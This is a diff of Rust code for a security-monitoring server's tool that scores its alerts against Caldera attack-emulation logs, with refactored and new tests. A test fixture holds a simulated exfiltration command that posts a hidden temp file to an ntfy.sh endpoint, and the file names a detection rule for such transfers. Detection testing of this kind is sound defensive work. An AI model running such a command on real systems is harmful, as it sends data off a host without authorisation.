@@ -1,12 +1,18 @@
 //! `soc-server harness caldera`: scores the alerts this server raised
 //! during a Caldera operation against the operation's event logs.
+//!
+//! The server has the alerts but not the events behind them, so a step is
+//! credited when an alert's evidence runs the step's own command. An alert
+//! that only shares the step's host and time is reported as ambiguous, not as
+//! a detection. (Process-lineage labels, which tie by what a step started
+//! rather than by its text, need the events; replays have them.)
 
 use std::path::{Path, PathBuf};
 
 use anyhow::Context;
 use soc_detect::AlertHistory;
 use soc_harness::report::{Source, markdown};
-use soc_harness::{Detection, Operation, Options, score};
+use soc_harness::{Campaign, Context as Truth, Detection, Operation, Options, score};
 use soc_notify::Severity;
 
 use crate::Config;
@@ -80,7 +86,12 @@ pub fn caldera(cfg: &Config, args: &Args) -> anyhow::Result<String> {
     if let Some(s) = args.min_severity {
         opts.min_severity = s;
     }
-    let card = score(&op, read_alerts(&history)?, &opts);
+    let card = score(
+        &Campaign::single(op),
+        read_alerts(&history)?,
+        &opts,
+        &Truth::default(),
+    );
     if let Some(p) = &args.json {
         std::fs::write(p, serde_json::to_string_pretty(&card)?)
             .with_context(|| format!("writing {}", p.display()))?;
@@ -101,15 +112,8 @@ mod tests {
         chrono::DateTime::parse_from_rfc3339(s).unwrap().to_utc()
     }
 
-    #[test]
-    fn scores_the_servers_alert_history() {
-        let dir = tempfile::tempdir().unwrap();
-        let cfg = Config::from_toml(&format!(
-            "data_dir = {:?}",
-            dir.path().display().to_string()
-        ))
-        .unwrap();
-        let alert = |id: &str, fired: &str, time: &str, cmd: &str| Alert {
+    fn alert(id: &str, fired: &str, time: &str, cmd: &str) -> Alert {
+        Alert {
             id: id.into(),
             rule_id: "r1".into(),
             rule_name: "Command Sends Data to a Notification or Webhook Service".into(),
@@ -125,12 +129,32 @@ mod tests {
                 .to_vec(),
             rows: vec![vec![time.into(), "web01".into(), cmd.into()]],
             sql: String::new(),
-        };
-        // One alert in the rotated file, one in the current one.
-        let entry = |a| HistoryEntry {
+        }
+    }
+
+    fn entry(a: Alert) -> HistoryEntry {
+        HistoryEntry {
             alert: a,
             deliveries: vec![],
-        };
+        }
+    }
+
+    /// A one-step operation: `curl -s -d@/tmp/.r https://ntfy.sh/x7q` on web01.
+    const LOGS: &str = r#"[{"command": "curl -s -d@/tmp/.r https://ntfy.sh/x7q", "status": 0,
+                 "delegated_timestamp": "2026-12-02T03:02:02Z",
+                 "finished_timestamp": "2026-12-02T03:02:04Z",
+                 "agent_metadata": {"host": "web01"},
+                 "attack_metadata": {"tactic": "exfiltration", "technique_id": "T1567.004"}}]"#;
+
+    fn config(dir: &Path) -> Config {
+        Config::from_toml(&format!("data_dir = {:?}", dir.display().to_string())).unwrap()
+    }
+
+    #[test]
+    fn scores_the_servers_alert_history() {
+        let dir = tempfile::tempdir().unwrap();
+        let cfg = config(dir.path());
+        // One alert in the rotated file, one in the current one.
         AlertHistory::open(dir.path().join("alert_history.jsonl.1"))
             .append(&entry(alert(
                 "a1",
@@ -148,15 +172,7 @@ mod tests {
             )))
             .unwrap();
         let logs = dir.path().join("ops.json");
-        std::fs::write(
-            &logs,
-            r#"[{"command": "curl -s -d@/tmp/.r https://ntfy.sh/x7q", "status": 0,
-                 "delegated_timestamp": "2026-12-02T03:02:02Z",
-                 "finished_timestamp": "2026-12-02T03:02:04Z",
-                 "agent_metadata": {"host": "web01"},
-                 "attack_metadata": {"tactic": "exfiltration", "technique_id": "T1567.004"}}]"#,
-        )
-        .unwrap();
+        std::fs::write(&logs, LOGS).unwrap();
         let json = dir.path().join("card.json");
         let md = caldera(
             &cfg,
@@ -168,19 +184,24 @@ mod tests {
         )
         .unwrap();
         assert!(
-            md.contains("| Detected / 已偵測 | **1** (1 by command"),
+            md.contains(
+                "| Detected / 已偵測 | **1** (0 by labelled event / 依標註事件, 1 by command"
+            ),
             "{md}"
         );
         assert!(md.contains("after 4 min 56 s"), "{md}");
         // The later alert is outside the run and its tail.
         assert!(
-            md.contains("| Alerts tied to no step / 未對應任何步驟的告警 | 0 |"),
+            md.contains(
+                "| Alerts during a run tied to no step / 演練期間未對應任何步驟的告警 | 0 |"
+            ),
             "{md}"
         );
         let card: serde_json::Value =
             serde_json::from_str(&std::fs::read_to_string(&json).unwrap()).unwrap();
-        assert_eq!(card["steps"][0]["ties"][0]["strength"], "command");
-        assert_eq!(card["steps"][0]["ties"][0]["latency_secs"], 296);
+        let tie = &card["operations"][0]["steps"][0]["ties"][0];
+        assert_eq!(tie["strength"], "command");
+        assert_eq!(tie["latency_secs"], 296);
 
         let err = caldera(
             &cfg,
@@ -194,5 +215,37 @@ mod tests {
         assert!(err.to_string().contains("no alert history"), "{err}");
         assert!(parse_severity("bogus").is_err());
         assert_eq!(parse_severity("Informational").unwrap(), Severity::Info);
+    }
+
+    /// An alert on the step's host at the step's time, about another command,
+    /// is not a detection: it is reported as ambiguous.
+    #[test]
+    fn an_alert_that_only_coincides_with_a_step_is_ambiguous_not_a_detection() {
+        let dir = tempfile::tempdir().unwrap();
+        let cfg = config(dir.path());
+        AlertHistory::open(dir.path().join("alert_history.jsonl"))
+            .append(&entry(alert(
+                "a1",
+                "2026-12-02T03:07:00Z",
+                "2026-12-02T03:02:03Z",
+                "rsync -a /srv/backup /mnt/offsite",
+            )))
+            .unwrap();
+        let logs = dir.path().join("ops.json");
+        std::fs::write(&logs, LOGS).unwrap();
+        let md = caldera(
+            &cfg,
+            &Args {
+                event_logs: logs,
+                ..Default::default()
+            },
+        )
+        .unwrap();
+        assert!(md.contains("| Detected / 已偵測 | **0** "), "{md}");
+        assert!(
+            md.contains("同主機同時間的告警，無證據連到該步驟） | 1 |"),
+            "{md}"
+        );
+        assert!(md.contains("ambiguous (host and time)"), "{md}");
     }
 }
